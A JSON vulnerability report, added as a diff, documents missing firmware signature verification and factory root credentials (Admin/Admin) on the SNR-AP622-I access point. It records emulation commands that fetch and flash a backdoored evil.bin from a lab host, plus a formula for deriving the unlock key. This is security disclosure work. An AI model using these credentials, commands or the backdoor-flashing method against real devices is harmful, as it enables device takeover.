@@ -1,0 +1,44 @@
+{
+  "id": "B15-13",
+  "vendor": "SNR",
+  "product": "SNR-AP622-I",
+  "title": "Firmware update chain performs no signature verification: sysupgrade only compares the board name found in unsigned fwtool metadata (platform_check_image is a no-op for this board, --force skips a failed check), URL upgrades are downloaded with curl -k, and nand_upgrade_tar flashes the tar members unchecked; an on-path attacker or the factory Admin/Admin SSH account (uid 0) can flash a backdoored image",
+  "cwe": "CWE-494 (Download of Code Without Integrity Check); CWE-347 (Improper Verification of Cryptographic Signature); CWE-295 (Improper Certificate Validation); related: CWE-798 (Use of Hard-coded Credentials, factory account Admin/Admin)",
+  "cvss31": "7.5 CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:H",
+  "cvss31_note": "On-path attacker substituting the image of an administrator-initiated URL upgrade (http/tftp allowed, https with curl -k). Chained with the factory SSH credentials Admin/Admin (uid 0, dropbear password login on by default) the same result needs no admin action: 9.8 CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H. The queue entry listed both issues (NO_VERIFY, OTHER_AUTH); this report leads with NO_VERIFY.",
+  "status": "confirmed",
+  "status_original": "NO_VERIFY (queue issue #1, cve_candidate yes); issue #2 default credentials confirmed as well",
+  "firmware_file": "/home/tangzhizhuo/FirmwareUpdateAudit/downloads/batch_15/snr/NWS-SNR-AP622-I-1.2.6-2612021341-e0c4572b.bin",
+  "sha256": "f9841c65bfde6c3e87978d8a7c3eb52db21c7609909363de7d177f7c7b59cca8",
+  "file_url": "https://data.nag.ru/SNR%20WiFi/SOHO%20AP/Firmware/NWS-SNR-AP622-I-1.2.6-2612021341-e0c4572b.bin",
+  "report_date": "2026-12-29",
+  "screenshots": [
+    "image/1.png",
+    "image/2.png",
+    "image/3.png",
+    "image/4_emulation.png",
+    "image/5_emulation.png"
+  ],
+  "emulation": {
+    "level": "full_system",
+    "status": "partially_confirmed",
+    "arch": "aarch64",
+    "command": "unshare -Urn python3 poc/emu/run_vm.py <_work> <out>  (qemu-system-aarch64 -accel tcg -cpu cortex-a53 -smp 2 -m 1024M -machine virt,gic-version=2 -dtb board.dtb -kernel debian/linux -initrd boot.cpio -append 'console=ttyAMA0,115200 rdinit=/init rootfstype=ramfs panic=0 loglevel=7 net.ifnames=0' -serial file:console.log -serial file:guest.log -netdev user,id=n0,ipv6=off,restrict=off,hostfwd=tcp:127.0.0.1:<port>-10.0.2.15:22 -device virtio-net-device,netdev=n0,mac=52:54:00:15:13:01); in the guest: sysupgrade -T /lab/{orig,evil,ctrl_otherboard}.bin, sysupgrade -F -T ..., curl [-k] https://10.0.2.2:8443/evil.bin, wlc_upgrade https://10.0.2.2:8443/evil.bin; host: ssh -p <port> Admin@127.0.0.1 id with SSH_ASKPASS=Admin",
+    "observed": "sysupgrade -T evil.bin rc=0; sysupgrade -T ctrl_otherboard.bin 'Device snr-ap622-i not supported by this image' rc=1; sysupgrade -F -T ctrl_otherboard.bin rc=0; curl without -k rc=60 (Cert verify failed), with -k rc=0; wlc_upgrade: Check firmware... / Version: 9.9.9 / Store firmware... / Install firmware... / Performing system upgrade...; upgrader: 'ubiupdatevol: error!: UBI is not present in the system' (x2) -> 'sysupgrade successful' -> reboot; ssh Admin/Admin -> uid=0(Admin) gid=0(root). Level 2 (qemu-aarch64, vendor fwtool): forged evil.bin accepted (rc=0), metadata byte flipped without trailer re-stamp -> 'CRC error' rc=1.",
+    "screenshots": [
+      "image/4_emulation.png",
+      "image/5_emulation.png"
+    ],
+    "reason": "The vendor rootfs (procd, dropbear, sysupgrade, fwtool, curl, wlc_upgrade, upgrader) ran unmodified in full-system QEMU with a Debian 6.1.0-50-arm64 kernel, and every step up to the flash write was observed. QEMU virt has no NAND and the Debian kernel ships no MTD device driver, so the ubiupdatevol writes failed and the persistence of the backdoored firmware (reboot into it) was not shown; the Web upload endpoint and the ubus task path were not exercised. Emulation aids: tmpfs on /data for store(), file-backed factory data, 10.0.2.15/24 on eth0."
+  },
+  "corrections": [
+    "lib/upgrade/platform.sh: the snr-ap622-i no-op of platform_check_image is at lines 58-61 (original report: 39-45, which is the ubus fwupdate branch of other boards)",
+    "lib/upgrade/nand.sh: nand_upgrade_tar spans lines 291-339 with the writes at 321, 330-331, 335-336 (original: 296-341)",
+    "sbin/sysupgrade: --force bypass is at lines 202-214 (original: 203-210)",
+    "usr/lib/lua/nws/wlc/firmware.lua: store() is lines 92-105, the storage name is built in info() lines 47-52 (original: 70-89)",
+    "fwtool metadata block starts at offset 15493104 (JSON text at 15493115), 16-byte trailer at 15493297 (original: 15493132)",
+    "Admin login shell: the image ships /bin/ash, but etc/uci-defaults/01_change_admin_entry_point replaces it with /usr/bin/login_wrapper on first boot; interactive SSH goes to the wlc_cli_entry password wizard, while 'ssh Admin@device <command>' still runs as root through the wrapper's 'exec /bin/ash $*' branch (confirmed in QEMU). The original report's 'SSH lands directly in /bin/ash' needs this nuance; its conclusion holds.",
+    "The fwtool trailer CRC32 of the vendor image was not reproduced from the metadata bytes (no CRC-32 variant tried matched); the forged trailer was produced with the vendor's own fwtool instead of a re-implementation."
+  ],
+  "notes": "Re-verified statically: all quoted paths/lines, FIT tree (crc32+sha1 hash nodes only, no signature node, configuration references kernel@1 and fdt@1 only), absence of fwtool_check_signature/usign/openssl in sbin/, lib/upgrade/, etc/init.d/ and firmware.lua (byte search), MD5 hash of Admin (openssl passwd -1 -salt K0mgkcxh Admin), /etc/openwrt.config without CONFIG_CUSTOM_ID. PoC image evil.bin (SHA-256 61de6f66749ce32db840090f98f9224fb4a9ae9c363406f8725e2f22827c53b3): vendor CONTROL/kernel, root = vendor SquashFS + /etc/init.d/poc_backdoor, forged metadata version 9.9.9 stamped by the vendor fwtool under qemu-aarch64. Scripts in poc/ (poc/emu/reproduce.sh), raw emulation logs in poc/emu/evidence/. Codex's earlier run in emulation_evidence/ (vendor userspace boots, HTTPS 200) was read and used as the boot recipe; it had not tested the upgrade path. Deviation from the job prompt: ssh Tsinghua is not reachable from this host (the session already runs on the Tsinghua server), so all work was done locally inside report_dir. Secondary findings of the original report (derivable DEV_MODE unlock key sha256(toupper(MAC||SN)) in usr/bin/enter_shell_with_password + sbin/macsn-keygen; unsanitized metadata fields driving the storage path; CLI URL command injection) were not re-verified dynamically and are outside this report's title."
+}
